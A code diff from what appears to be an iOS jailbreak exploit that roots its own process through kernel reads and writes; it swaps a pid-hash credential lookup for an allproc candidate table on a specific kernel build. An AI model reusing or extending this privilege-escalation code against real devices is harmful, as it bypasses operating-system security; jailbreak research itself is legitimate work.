@@ -853,12 +853,23 @@ int jb_rootify_self(jb_log_block_t logger)
         JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
     }
 
-    /* Primary: the SMR pid hash locates our own process and a root-cred
-     * source without needing allproc, and self-validates through our PID.
-     * Fallback: the static allproc candidate table. */
+    /* Primary: the static allproc candidate table, validated by LIST_HEAD
+     * semantics.  The SMR pid-hash path needs the kernel's actual hash
+     * constants, which the 24B119/T8122 build does not share with the
+     * Dopamine fork this format came from (its fmix32 constants are absent
+     * from this kernel binary), and each failed slot burns a full retarget
+     * cycle of ANE operations.  Every extra operation widens the window for
+     * the stray-store corruption behind the mutex-interlock panic, so the
+     * dead pid-hash probes are disabled (kept behind --run-pidhash for
+     * diagnosis). */
     uint64_t pidHashRoot = 0;
-    status = JBFindSelfViaPidHash(info.kernelSlide, &selfProc, &pidHashRoot,
-                                  logger);
+    BOOL tryPidHash = getenv("TERMINUS_RUN_PIDHASH") != NULL;
+    if (tryPidHash) {
+        status = JBFindSelfViaPidHash(info.kernelSlide, &selfProc,
+                                      &pidHashRoot, logger);
+    } else {
+        status = JBFail(@"pid-hash probes disabled (use --run-pidhash)");
+    }
     if (status == KRWStatusOK) {
         kernProc = pidHashRoot;
     } else {
